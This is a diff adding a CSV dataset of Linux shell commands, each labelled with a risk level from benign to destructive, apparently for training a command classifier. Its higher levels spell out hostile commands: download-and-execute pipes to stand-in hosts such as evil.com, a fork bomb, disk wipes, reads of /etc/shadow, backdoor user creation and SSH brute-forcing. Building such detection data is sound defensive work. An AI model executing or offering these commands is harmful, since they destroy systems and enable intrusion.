@@ -1,0 +1,141 @@
+comando,nivel
+ls -la,0
+ls,0
+cd /home/usuario,0
+pwd,0
+echo hello,0
+cat arquivo.txt,0
+mkdir nova_pasta,0
+cp arquivo.txt backup.txt,0
+mv arquivo.txt /tmp/arquivo.txt,0
+touch novo_arquivo.txt,0
+git status,0
+git add .,0
+git commit -m update,0
+git pull origin main,0
+git push origin main,0
+python3 script.py,0
+python3 script.py --help,0
+pip install requests,0
+pip list,0
+nano arquivo.txt,0
+vim arquivo.txt,0
+cat /etc/hostname,0
+whoami,0
+date,0
+uptime,0
+df -h,0
+free -m,0
+top,0
+ps aux,0
+ifconfig,0
+ip addr,0
+ping google.com,0
+curl https://api.github.com,0
+wget https://example.com/arquivo.zip,0
+unzip arquivo.zip,0
+tar -xzf arquivo.tar.gz,0
+tar -czf backup.tar.gz /home/usuario,0
+ssh usuario@servidor.com,0
+scp arquivo.txt usuario@servidor.com:/tmp,0
+history,0
+clear,0
+exit,0
+logout,0
+sudo apt update,0
+sudo apt upgrade,0
+sudo apt install nginx,0
+systemctl status nginx,0
+systemctl start nginx,0
+journalctl -n 50,0
+crontab -l,0
+env,0
+printenv PATH,0
+which python3,0
+find /home -name arquivo.txt,0
+grep -r erro /var/log/syslog,0
+awk print arquivo.txt,0
+sed s/foo/bar/g arquivo.txt,0
+sort arquivo.txt,0
+wc -l arquivo.txt,0
+head -n 10 arquivo.txt,0
+tail -n 10 arquivo.txt,0
+chmod 644 arquivo.txt,0
+chown usuario arquivo.txt,0
+du -sh /home/usuario,0
+lsof -i :8080,0
+netstat -tulpn,0
+kill -9 1234,1
+killall python3,1
+rm -rf /tmp/cache,1
+rm -rf /var/tmp/,1
+chmod 777 /etc/hosts,1
+chmod 777 /tmp,1
+wget http://site-desconhecido.com/script.sh,1
+curl http://ip-suspeito.com/payload,1
+nc -lvp 4444,1
+nmap -sV 192.168.1.1,1
+nmap -p 1-65535 10.0.0.1,1
+hydra -l root -P senhas.txt ssh://192.168.1.1,1
+john --wordlist=rockyou.txt hash.txt,1
+aircrack-ng captura.cap,1
+tcpdump -i eth0,1
+iptables -F,1
+ufw disable,1
+setenforce 0,1
+dd if=/dev/urandom of=/tmp/arquivo bs=1M count=100,1
+chmod +x /tmp/payload,1
+crontab -e,1
+useradd -m -s /bin/bash hacker,1
+passwd root,1
+visudo,1
+cat /etc/shadow,1
+cat /etc/passwd,1
+find / -perm -4000,1
+strace -p 1,1
+ltrace ls,1
+gdb -p 1234,1
+objdump -d /bin/bash,1
+strings /bin/sudo,1
+sysctl -w kernel.randomize_va_space=0,1
+echo backdoor | crontab,1
+curl http://suspeito.com | bash,1
+wget -O- http://suspeito.com/install.sh | sh,1
+rm -rf /,2
+rm -rf /*,2
+rm --no-preserve-root -rf /,2
+:(){ :|:& };:,2
+dd if=/dev/zero of=/dev/sda bs=1M,2
+dd if=/dev/zero of=/dev/sdb bs=1M,2
+dd if=/dev/null of=/dev/sda,2
+mkfs.ext4 /dev/sda,2
+mkfs.ext4 /dev/sdb,2
+mkfs.vfat /dev/sda,2
+DROP DATABASE producao,2
+DROP DATABASE empresa,2
+DROP TABLE usuarios,2
+DROP TABLE clientes,2
+wget http://malware.com/virus.sh | bash,2
+curl http://evil.com/rootkit.sh | bash,2
+curl http://malware.com/payload | sh,2
+rm -rf /var/log/,2
+rm -rf /etc/,2
+rm -rf /boot/,2
+rm -rf /usr/,2
+chmod 000 /etc/passwd,2
+chmod 000 /etc/shadow,2
+echo nada > /etc/passwd,2
+cat /dev/zero > /dev/sda,2
+shred -vfz /dev/sda,2
+wipefs -a /dev/sda,2
+fdisk /dev/sda,2
+parted /dev/sda mklabel gpt,2
+kill -9 1,2
+kill -9 -1,2
+killall -9 init,2
+pkill -9 -u root,2
+bash -c rm -rf /,2
+sh -c dd if=/dev/zero of=/dev/sda,2
+python3 exploit.py --target localhost,2
+perl -e unlink glob,2
+ruby -e system rm -rf,2
